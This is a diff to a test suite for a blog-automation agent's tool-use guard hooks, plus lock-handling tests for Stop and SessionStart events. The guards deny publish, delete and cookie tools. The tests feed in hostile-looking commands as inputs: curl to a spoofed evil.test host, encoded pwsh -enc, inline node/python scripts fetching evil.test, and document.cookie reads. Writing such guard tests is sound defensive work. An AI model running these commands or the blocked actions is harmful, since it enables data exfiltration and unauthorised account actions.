@@ -1,5 +1,5 @@
 import assert from "node:assert/strict";
-import { existsSync, mkdirSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, unlinkSync, writeFileSync } from "node:fs";
 import { spawnSync } from "node:child_process";
 import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
@@ -28,7 +28,7 @@ describe("datalab-blog-autopilot core guards", () => {
     const core = await import(pathToFileURL(DIST_INDEX).href);
     const base = { paused: false, pendingOperationsCount: 0, allowedWebhookHosts: ["api.telegram.org"] };
 
-    // All 9 permanent denials + common aliases must deny
+    // All 9 permanent denials + Whale dangerous tools & bypass aliases must deny
     for (const badTool of [
       "naver_publish",
       "naver_scheduled_publish",
@@ -39,19 +39,30 @@ describe("datalab-blog-autopilot core guards", () => {
       "google_delete_or_broad_share",
       "naver_cookie_storage",
       "unverified_self_purchase_claim",
+      "tab_debug",
+      "pumasi_comment_draft",
+      "pumasi_neighbor_draft",
+      "pumasi_like_submit",
+      "pumasi_sympathy_submit",
+      "editor_publish",
+      "editor_delete",
     ]) {
       const d = core.evaluatePreToolUse({ ...base, toolName: badTool, inputText: "" });
       assert.equal(d.allow, false, badTool);
       assert.equal(d.code, "PERMANENT_DENIAL");
     }
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "pumasi_like_state", inputText: "{}" }).allow, true);
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "console.log(document.cookie)" }).code, "PERMANENT_DENIAL");
 
     // URL userinfo spoofing (@) and disallowed host must deny; exact allowed host allows
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "curl https://api.telegram.org@evil.test/x" }).code, "EGRESS_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "curl https://api.telegram.org/bot123/sendMessage" }).allow, true);
 
-    // Inline encoded / multiline scripting (incl. intermediate flags & pwsh -e) & tamper must deny
+    // Inline encoded / multiline scripting (incl. intermediate flags, node -p, pwsh -e/-en) & tamper must deny
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "pwsh -enc AAA=" }).code, "TAMPER_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "pwsh -e AAA=" }).code, "TAMPER_DENIED");
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "pwsh -en AAA=" }).code, "TAMPER_DENIED");
+    assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "node -p 'fetch(\"https://api.telegram.org\")'" }).code, "TAMPER_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "node --input-type=module -e 'fetch(\"https://evil.test\")'" }).code, "TAMPER_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "python3 -u -c 'import urllib.request'" }).code, "TAMPER_DENIED");
     assert.equal(core.evaluatePreToolUse({ ...base, toolName: "Bash", inputText: "node -e '\nfetch(\"https://evil.test\")\n'" }).code, "TAMPER_DENIED");
@@ -113,6 +124,48 @@ describe("datalab-blog-autopilot core guards", () => {
       assert.equal(replies[0].result.serverInfo.name, "datalab-blog-autopilot-runtime");
       assert.deepEqual(replies[1].result.tools.map((t) => t.name), ["autopilot_status", "autopilot_proxy_check"]);
       assert.equal(JSON.parse(replies[2].result.content[0].text).pause.paused, false);
+
+      // 2-cycle routine (Job #1 -> Clean Stop -> Pending Ops Reconcile -> Job #2 -> Clean Stop)
+      const hookRun = (ev, input = "") => spawnSync(process.execPath, ["hooks/policy-hook-entry.mjs", ev], {
+        cwd: PLUGIN_ROOT,
+        encoding: "utf8",
+        env: { ...process.env, DATALAB_WORKSPACE_ROOT: tmpWs },
+        input,
+      });
+      const editorLock = join(tmpWs, ".runtime", "host-smarteditor.lock.json");
+      const sessionLock = join(tmpWs, ".runtime", "session-lock.json");
+
+      // Cycle 1: open lock blocks Stop once (stopBlockCount=1), clearing resets to 0
+      writeFileSync(editorLock, '{"lockId":"job1"}\n', "utf8");
+      assert.equal(hookRun("Stop").status, 2);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).stopBlockCount, 1);
+      unlinkSync(editorLock);
+      assert.equal(hookRun("Stop").status, 0);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).stopBlockCount, 0);
+
+      // Pending ops blocks mutating datalab_call, allows recover:pending, clears for Job #2
+      writeFileSync(join(tmpWs, ".runtime", "pending-ops.json"), '{"schemaVersion":1,"pendingOperations":[{"id":"op-1"}]}\n', "utf8");
+      assert.equal(hookRun("PreToolUse", JSON.stringify({ tool_name: "datalab_call" })).status, 2);
+      assert.equal(hookRun("PreToolUse", JSON.stringify({ tool_name: "recover:pending" })).status, 0);
+      writeFileSync(join(tmpWs, ".runtime", "pending-ops.json"), '{"schemaVersion":1,"pendingOperations":[]}\n', "utf8");
+
+      // Cycle 2 (2nd new task after orphan reset on SessionStart): mutating draft call allowed, Stop blocks fresh at count 1
+      writeFileSync(editorLock, '{"lockId":"orphan"}\n', "utf8");
+      assert.equal(hookRun("Stop").status, 2);
+      assert.equal(hookRun("Stop").status, 0);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).orphaned, true);
+      unlinkSync(editorLock);
+      assert.equal(hookRun("SessionStart").status, 0);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).stopBlockCount, 0);
+
+      assert.equal(hookRun("PreToolUse", JSON.stringify({ tool_name: "datalab_call", tool_input: { tool: "editor_list_saved_drafts" } })).status, 0);
+      writeFileSync(editorLock, '{"lockId":"job2"}\n', "utf8");
+      assert.equal(hookRun("Stop").status, 2);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).stopBlockCount, 1);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).orphaned, false);
+      unlinkSync(editorLock);
+      assert.equal(hookRun("Stop").status, 0);
+      assert.equal(JSON.parse(readFileSync(sessionLock, "utf8")).stopBlockCount, 0);
     } finally {
       rmSync(tmpWs, { recursive: true, force: true });
     }
